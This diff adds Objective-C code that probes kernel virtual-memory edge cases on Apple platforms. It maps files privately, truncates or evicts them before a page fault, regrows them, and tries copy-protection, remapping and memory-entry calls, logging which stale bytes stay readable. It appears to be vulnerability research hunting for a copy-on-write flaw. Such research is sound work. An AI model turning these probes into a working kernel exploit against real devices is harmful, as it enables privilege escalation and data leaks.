@@ -1421,6 +1421,179 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
                     vm_deallocate(mach_task_self(), slBase, ps * 2);
                 }
 
+                // Phase 2C.8: vnode_pager / vm_fault_page boundary probes (evict before fault, trunc->regrow, VM_PROT_COPY)
+#ifndef VM_PROT_COPY
+#define KP_VM_PROT_COPY 0x10
+#else
+#define KP_VM_PROT_COPY VM_PROT_COPY
+#endif
+                // 2C.8a: F_NOCACHE MAP_PRIVATE -> trunc(0)+fsync+msync(MS_INVALIDATE)+madvise(MADV_DONTNEED) BEFORE fault + unlink + pipe copyin
+                {
+                    NSString *evPath = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_evict_%d.bin", getpid()]];
+                    int ewfd = open(evPath.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                    if (ewfd >= 0) {
+                        fcntl(ewfd, F_NOCACHE, 1);
+                        ssize_t ew0 = write(ewfd, buf0, ps);
+                        ssize_t ew1 = write(ewfd, buf1, ps);
+                        fsync(ewfd);
+                        close(ewfd);
+                        int erfd = open(evPath.fileSystemRepresentation, O_RDONLY);
+                        int etfd = open(evPath.fileSystemRepresentation, O_RDWR);
+                        if (erfd >= 0 && etfd >= 0 && ew0 == (ssize_t)ps && ew1 == (ssize_t)ps) {
+                            fcntl(erfd, F_NOCACHE, 1);
+                            fcntl(etfd, F_NOCACHE, 1);
+                            void *evVa = mmap(NULL, ps * 2, PROT_READ | PROT_WRITE, MAP_PRIVATE, erfd, 0);
+                            uint8_t evMc0[2] = {0xff, 0xff}, evMc1[2] = {0xff, 0xff}, evMc2[2] = {0xff, 0xff};
+                            if (mcFn3 && evVa != MAP_FAILED) mcFn3(evVa, ps * 2, (char *)evMc0);
+                            int evTr = ftruncate(etfd, 0);
+                            int evFs = fsync(etfd);
+                            int evMs = (evVa != MAP_FAILED) ? msync(evVa, ps * 2, MS_INVALIDATE) : -1;
+                            int evMa = (evVa != MAP_FAILED) ? madvise(evVa, ps * 2, MADV_DONTNEED) : -1;
+                            if (mcFn3 && evVa != MAP_FAILED) mcFn3(evVa, ps * 2, (char *)evMc1);
+                            int evUnl = unlink(evPath.fileSystemRepresentation);
+                            NSMutableArray<NSString *> *evFillPaths = [NSMutableArray array];
+                            uint8_t *evFillBuf = malloc(ps * 2);
+                            if (evFillBuf) {
+                                memset(evFillBuf, 0xEE, ps * 2);
+                                for (int fi = 0; fi < 4; fi++) {
+                                    NSString *fp = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_evfill_%d_%d.bin", getpid(), fi]];
+                                    int ffd = open(fp.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                                    if (ffd >= 0) {
+                                        fcntl(ffd, F_NOCACHE, 1);
+                                        (void)write(ffd, evFillBuf, ps * 2);
+                                        fsync(ffd);
+                                        close(ffd);
+                                        [evFillPaths addObject:fp];
+                                    }
+                                }
+                                free(evFillBuf);
+                            }
+                            int pfd[2] = {-1, -1};
+                            ssize_t pipeWr = -99, pipeRd = -99;
+                            int pipeErr = 0;
+                            uint8_t pipeBytes[16] = {0};
+                            if (evVa != MAP_FAILED && pipe(pfd) == 0) {
+                                pipeWr = write(pfd[1], (const uint8_t *)evVa + ps, sizeof(pipeBytes));
+                                if (pipeWr < 0) pipeErr = errno;
+                                else if (pipeWr > 0) pipeRd = read(pfd[0], pipeBytes, (size_t)pipeWr);
+                                close(pfd[0]);
+                                close(pfd[1]);
+                            }
+                            uint8_t evB0 = 0, evB1 = 0;
+                            vm_size_t evGot = 0;
+                            kern_return_t evRd0 = (evVa != MAP_FAILED) ? vm_read_overwrite(mach_task_self(), (vm_address_t)evVa, 1, (vm_address_t)&evB0, &evGot) : KERN_INVALID_ARGUMENT;
+                            kern_return_t evRd1 = (evVa != MAP_FAILED) ? vm_read_overwrite(mach_task_self(), (vm_address_t)evVa + ps, 1, (vm_address_t)&evB1, &evGot) : KERN_INVALID_ARGUMENT;
+                            if (mcFn3 && evVa != MAP_FAILED) mcFn3(evVa, ps * 2, (char *)evMc2);
+                            [report appendFormat:@"  fileSnapEvictBeforeFault(tr=%d,fs=%d,ms=%d,ma=%d,unl=%d,mc=%02x,%02x->%02x,%02x->%02x,%02x): pipe=%ld(err=%d,rd=%ld,b0=0x%02x) p0=(0x%x:0x%02x) p1=(0x%x:0x%02x)\n",
+                             evTr, evFs, evMs, evMa, evUnl,
+                             evMc0[0], evMc0[1], evMc1[0], evMc1[1], evMc2[0], evMc2[1],
+                             (long)pipeWr, pipeErr, (long)pipeRd, pipeBytes[0], evRd0, evB0, evRd1, evB1];
+                            for (NSString *fp in evFillPaths) unlink(fp.fileSystemRepresentation);
+                            if (evVa != MAP_FAILED) munmap(evVa, ps * 2);
+                        }
+                        if (erfd >= 0) close(erfd);
+                        if (etfd >= 0) close(etfd);
+                        unlink(evPath.fileSystemRepresentation);
+                    }
+                }
+
+                // 2C.8b: F_NOCACHE MAP_PRIVATE -> ftruncate(0) -> regrow ftruncate(2*ps) + pwrite(0xDD) + msync(MS_INVALIDATE) BEFORE fault
+                {
+                    NSString *rgPath = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_regrow_%d.bin", getpid()]];
+                    int rwfd = open(rgPath.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                    if (rwfd >= 0) {
+                        fcntl(rwfd, F_NOCACHE, 1);
+                        ssize_t rw0 = write(rwfd, buf0, ps);
+                        ssize_t rw1 = write(rwfd, buf1, ps);
+                        fsync(rwfd);
+                        close(rwfd);
+                        int rrfd = open(rgPath.fileSystemRepresentation, O_RDONLY);
+                        int rtfd = open(rgPath.fileSystemRepresentation, O_RDWR);
+                        if (rrfd >= 0 && rtfd >= 0 && rw0 == (ssize_t)ps && rw1 == (ssize_t)ps) {
+                            fcntl(rrfd, F_NOCACHE, 1);
+                            fcntl(rtfd, F_NOCACHE, 1);
+                            void *rgVa = mmap(NULL, ps * 2, PROT_READ, MAP_PRIVATE, rrfd, 0);
+                            uint8_t rgMcPre[2] = {0xff, 0xff}, rgMcPost[2] = {0xff, 0xff};
+                            if (mcFn3 && rgVa != MAP_FAILED) mcFn3(rgVa, ps * 2, (char *)rgMcPre);
+                            int rgTr0 = ftruncate(rtfd, 0);
+                            int rgTr2 = ftruncate(rtfd, (off_t)(ps * 2));
+                            ssize_t rgPw = -1;
+                            uint8_t *rgBuf = malloc(ps * 2);
+                            if (rgBuf) {
+                                memset(rgBuf, 0xDD, ps * 2);
+                                rgPw = pwrite(rtfd, rgBuf, ps * 2, 0);
+                                free(rgBuf);
+                            }
+                            int rgFs = fsync(rtfd);
+                            int rgMs = (rgVa != MAP_FAILED) ? msync(rgVa, ps * 2, MS_INVALIDATE) : -1;
+                            if (mcFn3 && rgVa != MAP_FAILED) mcFn3(rgVa, ps * 2, (char *)rgMcPost);
+                            uint8_t rgB0 = 0, rgB1 = 0, rgRemB1 = 0;
+                            vm_size_t rgGot = 0;
+                            kern_return_t rgRd0 = (rgVa != MAP_FAILED) ? vm_read_overwrite(mach_task_self(), (vm_address_t)rgVa, 1, (vm_address_t)&rgB0, &rgGot) : KERN_INVALID_ARGUMENT;
+                            kern_return_t rgRd1 = (rgVa != MAP_FAILED) ? vm_read_overwrite(mach_task_self(), (vm_address_t)rgVa + ps, 1, (vm_address_t)&rgB1, &rgGot) : KERN_INVALID_ARGUMENT;
+                            vm_address_t rgRem = 0;
+                            vm_prot_t rgRC = 0, rgRM = 0;
+                            kern_return_t rgRemKr = (rgVa != MAP_FAILED) ? vm_remap(mach_task_self(), &rgRem, ps * 2, 0, VM_FLAGS_ANYWHERE, mach_task_self(), (vm_address_t)rgVa, TRUE, &rgRC, &rgRM, VM_INHERIT_COPY) : KERN_INVALID_ARGUMENT;
+                            kern_return_t rgRdRem = (rgRemKr == KERN_SUCCESS && rgRem) ? vm_read_overwrite(mach_task_self(), rgRem + ps, 1, (vm_address_t)&rgRemB1, &rgGot) : KERN_INVALID_ARGUMENT;
+                            [report appendFormat:@"  fileSnapTruncRegrow(tr0=%d,tr2=%d,pw=%ld,fs=%d,ms=%d,mc=%02x,%02x->%02x,%02x): p0=(0x%x:0x%02x) p1=(0x%x:0x%02x) rem=(0x%x,0x%x:0x%02x)\n",
+                             rgTr0, rgTr2, (long)rgPw, rgFs, rgMs, rgMcPre[0], rgMcPre[1], rgMcPost[0], rgMcPost[1],
+                             rgRd0, rgB0, rgRd1, rgB1, rgRemKr, rgRdRem, rgRemB1];
+                            if (rgRem) vm_deallocate(mach_task_self(), rgRem, ps * 2);
+                            if (rgVa != MAP_FAILED) munmap(rgVa, ps * 2);
+                        }
+                        if (rrfd >= 0) close(rrfd);
+                        if (rtfd >= 0) close(rtfd);
+                        unlink(rgPath.fileSystemRepresentation);
+                    }
+                }
+
+                // 2C.8c: PROT_READ MAP_PRIVATE + ftruncate(0) + VM_PROT_COPY / vm_write / MAP_MEM_VM_COPY boundary (vm_fault_page CoW check)
+                {
+                    NSString *cwPath = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_cowprot_%d.bin", getpid()]];
+                    int cwfd = open(cwPath.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                    if (cwfd >= 0) {
+                        fcntl(cwfd, F_NOCACHE, 1);
+                        ssize_t cw0 = write(cwfd, buf0, ps);
+                        ssize_t cw1 = write(cwfd, buf1, ps);
+                        fsync(cwfd);
+                        close(cwfd);
+                        int crfd = open(cwPath.fileSystemRepresentation, O_RDONLY);
+                        int ctfd = open(cwPath.fileSystemRepresentation, O_RDWR);
+                        if (crfd >= 0 && ctfd >= 0 && cw0 == (ssize_t)ps && cw1 == (ssize_t)ps) {
+                            fcntl(crfd, F_NOCACHE, 1);
+                            void *cwVa = mmap(NULL, ps * 2, PROT_READ, MAP_PRIVATE, crfd, 0);
+                            int cwTr = ftruncate(ctfd, 0);
+                            kern_return_t cwProtRW = (cwVa != MAP_FAILED) ? vm_protect(mach_task_self(), (vm_address_t)cwVa, ps * 2, FALSE, VM_PROT_READ | VM_PROT_WRITE) : KERN_INVALID_ARGUMENT;
+                            kern_return_t cwProtCp = (cwVa != MAP_FAILED) ? vm_protect(mach_task_self(), (vm_address_t)cwVa, ps * 2, FALSE, VM_PROT_READ | VM_PROT_WRITE | KP_VM_PROT_COPY) : KERN_INVALID_ARGUMENT;
+                            uint8_t cwVal = 0xCC, cwB0 = 0, cwB1 = 0, cwRemB1 = 0, cwEntB1 = 0;
+                            vm_size_t cwGot = 0;
+                            kern_return_t cwWr1 = (cwVa != MAP_FAILED) ? vm_write(mach_task_self(), (vm_address_t)cwVa + ps, (vm_offset_t)&cwVal, 1) : KERN_INVALID_ARGUMENT;
+                            kern_return_t cwRd0 = (cwVa != MAP_FAILED) ? vm_read_overwrite(mach_task_self(), (vm_address_t)cwVa, 1, (vm_address_t)&cwB0, &cwGot) : KERN_INVALID_ARGUMENT;
+                            kern_return_t cwRd1 = (cwVa != MAP_FAILED) ? vm_read_overwrite(mach_task_self(), (vm_address_t)cwVa + ps, 1, (vm_address_t)&cwB1, &cwGot) : KERN_INVALID_ARGUMENT;
+                            vm_address_t cwRem = 0;
+                            vm_prot_t cwRC = 0, cwRM = 0;
+                            kern_return_t cwRemKr = (cwVa != MAP_FAILED) ? vm_remap(mach_task_self(), &cwRem, ps * 2, 0, VM_FLAGS_ANYWHERE, mach_task_self(), (vm_address_t)cwVa, TRUE, &cwRC, &cwRM, VM_INHERIT_COPY) : KERN_INVALID_ARGUMENT;
+                            kern_return_t cwRdRem = (cwRemKr == KERN_SUCCESS && cwRem) ? vm_read_overwrite(mach_task_self(), cwRem + ps, 1, (vm_address_t)&cwRemB1, &cwGot) : KERN_INVALID_ARGUMENT;
+                            mach_port_t cwEnt = MACH_PORT_NULL;
+                            memory_object_size_t cwEntSz = ps * 2;
+                            kern_return_t cwMk = (makeEntryFn && cwVa != MAP_FAILED) ? makeEntryFn(mach_task_self(), &cwEntSz, (memory_object_offset_t)(uintptr_t)cwVa, VM_PROT_READ | 0x200000, &cwEnt, MACH_PORT_NULL) : KERN_INVALID_ARGUMENT;
+                            vm_address_t cwMap = 0;
+                            kern_return_t cwMapKr = (vmMapFn && cwEnt != MACH_PORT_NULL) ? vmMapFn(mach_task_self(), &cwMap, ps * 2, 0, VM_FLAGS_ANYWHERE, cwEnt, 0, TRUE, VM_PROT_READ, VM_PROT_READ, VM_INHERIT_NONE) : KERN_INVALID_ARGUMENT;
+                            kern_return_t cwRdEnt = (cwMapKr == KERN_SUCCESS && cwMap) ? vm_read_overwrite(mach_task_self(), cwMap + ps, 1, (vm_address_t)&cwEntB1, &cwGot) : KERN_INVALID_ARGUMENT;
+                            [report appendFormat:@"  fileSnapCowProtect(tr0=%d): protRW=0x%x protCp=0x%x wr1=0x%x p0=(0x%x:0x%02x) p1=(0x%x:0x%02x) rem=(0x%x,c=0x%x/m=0x%x,0x%x:0x%02x) entCp=(0x%x,0x%x,0x%x:0x%02x)\n",
+                             cwTr, cwProtRW, cwProtCp, cwWr1, cwRd0, cwB0, cwRd1, cwB1,
+                             cwRemKr, cwRC, cwRM, cwRdRem, cwRemB1, cwMk, cwMapKr, cwRdEnt, cwEntB1];
+                            if (cwMap) vm_deallocate(mach_task_self(), cwMap, ps * 2);
+                            if (cwEnt != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), cwEnt);
+                            if (cwRem) vm_deallocate(mach_task_self(), cwRem, ps * 2);
+                            if (cwVa != MAP_FAILED) munmap(cwVa, ps * 2);
+                        }
+                        if (crfd >= 0) close(crfd);
+                        if (ctfd >= 0) close(ctfd);
+                        unlink(cwPath.fileSystemRepresentation);
+                    }
+                }
+
                 if (seAddr) vm_deallocate(mach_task_self(), seAddr, ps * 2);
                 if (snapEntry != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), snapEntry);
                 if (remapCopy) vm_deallocate(mach_task_self(), remapCopy, ps * 2);
